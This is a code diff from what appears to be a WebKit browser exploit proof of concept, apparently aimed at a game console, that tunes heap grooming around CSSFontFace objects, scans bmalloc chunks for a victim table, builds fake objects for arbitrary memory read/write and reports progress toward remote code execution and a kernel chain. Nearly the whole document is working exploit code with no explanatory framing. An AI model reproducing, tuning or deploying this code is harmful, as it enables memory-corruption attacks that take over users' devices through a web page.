@@ -1,19 +1,10 @@
 //#region Constants
-// Was 2000; winner carrier index maxes at ~63 (reclaim lottery, not calibration input),
-// so 64..1999 were pure footprint (~0.55MB + ~1744 GC objects/load) churning the page pool
-// and pushing the victim to chunk edges (the CAL_TARGET_CHUNK_BOUNDARY failure). 256 = ~4x margin.
-const FACE_CARRIER_COUNT = 256;
+const FACE_CARRIER_COUNT = 2000;
 // Runtime geometry variant: default is the tuned 1700-pair lottery chain.
 // Set window.PAIR_VARIANT='small' for the 1200-pair memory experiment.
 const VARIANT_SMALL = typeof globalThis !== 'undefined' && globalThis.PAIR_VARIANT === 'small';
 const STREAM_PAIR_COUNT = VARIANT_SMALL ? 1200 : 1700;
 const STRING_CHAR_COUNT = 60;
-// Pre-load 0x50-class groom count: fills the nearly-full bmalloc chunk tail before the
-// CSSFontFace m_clients table is drawn, so it lands in a fresh chunk INTERIOR instead of
-// the last page (which trips CAL_TARGET_CHUNK_BOUNDARY — page0 would cross into the next,
-// unpopulated chunk). Window-overridable for on-console tuning.
-const CAL_GROOM_COUNT = (typeof globalThis !== 'undefined' && globalThis.CAL_GROOM_COUNT) || 2048;
-const cal_groom = [];
 const HASH_TABLE_OFFSET = 28;
 const HASH_TABLE_SIZE = 0x00400000;
 
@@ -1605,36 +1596,22 @@ function run_preplaced_graph(idx, plan) {
           walk(0, 2040);
           return out;
         };
-        // Every marker of a page load lands in the same chunk, and nearly
-        // always the same page, as the previous one, but each call restarted at
-        // the victim chunk page 0 and re-walked ~120 pages at ~36 ms per page.
-        // Start at the last hit and wrap: same search space, 4.5 s -> ~0.1 s.
-        let lastChunk = 0;
-        let lastPage = 0;
         const findMarker = (v, v2) => {
           // Only scan chunks known to be mapped: the victim chunk itself and
           // the core heap chunks seen in every boot (0x1000000000 is unmapped).
           const vc = victim_table - (victim_table % CHUNK_SIZE);
           const list = [vc, 0x1001b00000, 0x1000100000, 0x1000200000, 0x1000300000, 0x1001c00000, 0x1001d00000, 0x1001900000, 0x1001800000, 0x1001e00000, 0x1001f00000];
-          if (lastChunk) list.unshift(lastChunk);
-          const pages = CHUNK_SIZE / PAGE_SIZE;
           const seenC = {};
           for (let li = 0; li < list.length; li++) {
             const cb3 = list[li];
             if (!cb3 || seenC[cb3]) continue;
             seenC[cb3] = 1;
             send_beacon_sync('SCANCHUNK', 'cb=0x' + hex64(cb3) + '|v=0x' + hex64(v));
-            const first = cb3 === lastChunk ? lastPage : 0;
-            for (let k = 0; k < pages; k++) {
-              const pg = (first + k) % pages;
+            for (let pg = 0; pg < CHUNK_SIZE / PAGE_SIZE; pg++) {
               const pgb = cb3 + pg * PAGE_SIZE;
               const hits = pageMarkers(pgb, v);
               for (let hi = 0; hi < hits.length; hi++) {
-                if (exactAt(hits[hi] + 8, v2)) {
-                  lastChunk = cb3;
-                  lastPage = pg;
-                  return hits[hi];
-                }
+                if (exactAt(hits[hi] + 8, v2)) return hits[hi];
                 send_beacon_sync('FINDMISS', 'a=0x' + hex64(hits[hi]) + '|v2=0x' + hex64(v2));
               }
             }
@@ -1978,11 +1955,7 @@ function run_preplaced_graph(idx, plan) {
       cleanup_base4 = exact_baseline(dash_words(idx + 4));
       cleanup_base5 = exact_baseline(dash_words(idx + 5));
       cleanup_source = bytes_equal(source_host_before, source_host_after);
-      // marker_expected is only set deep in the main try (after calibration); an early
-      // calibration miss leaves it null, making bytes_equal structurally fail -> false
-      // PACKED_CLEANUP_UNSAFE. cleanup_carrier already byte-compares the full carrier
-      // (incl. the marker region), so fall back to it when marker_expected is null.
-      cleanup_marker = marker_expected === null ? cleanup_carrier : bytes_equal(marker_expected, marker_after);
+      cleanup_marker = bytes_equal(marker_expected, marker_after);
       cleanup_safe = cleanup_carrier && cleanup_base4 && cleanup_base5 && stable && cleanup_source && cleanup_marker;
     }
   } catch (e2) {
@@ -2060,7 +2033,6 @@ function run_preplaced_graph(idx, plan) {
 
 //#region Entry
 function beacon(tag, data) {
-  if (typeof poc_status_from_beacon === 'function') poc_status_from_beacon(tag, data);
   if (beacon_count >= BEACON_CAPACITY) return;
 
   BEACON_TAGS[beacon_count] = tag;
@@ -2234,13 +2206,6 @@ function flush_beacons() {
 }
 
 function verdict(value, kind) {
-  // RCE setup aborted (calibration/reclaim miss) before the kernel chain ran.
-  // Distinct from a clean groom miss: the WebKit stage itself didn't complete.
-  try {
-    if (kind !== 'pass' && typeof globalThis.setStatus === 'function') {
-      globalThis.setStatus('s-miss', 'SETUP MISS', 'RCE calibration failed \u2014 reload to retry');
-    }
-  } catch (ignore_v_status) {}
   settle(value, kind === 'pass');
 }
 
@@ -2352,14 +2317,6 @@ function pin_fake_object() {
 
 async function arw_main() {
   if (!check_environment()) return userland_done;
-  // Bias the 0x50 free list: occupy the stuck chunk tail with retained fillers so
-  // probe_face's m_clients table (allocated inside init_fontface) draws from a chunk
-  // interior, not the last page. Cheap vs the FACE_CARRIER_COUNT we just cut.
-  for (let g = 0; g < CAL_GROOM_COUNT; g++) {
-    const f = new Array(STRING_CHAR_COUNT);
-    for (let c = 0; c < STRING_CHAR_COUNT; c++) f[c] = 0x41 + (c & 15);
-    cal_groom.push(String.fromCharCode.apply(null, f));
-  }
   if (!init_fontface()) return userland_done;
 
   logger.info('trigger armed');
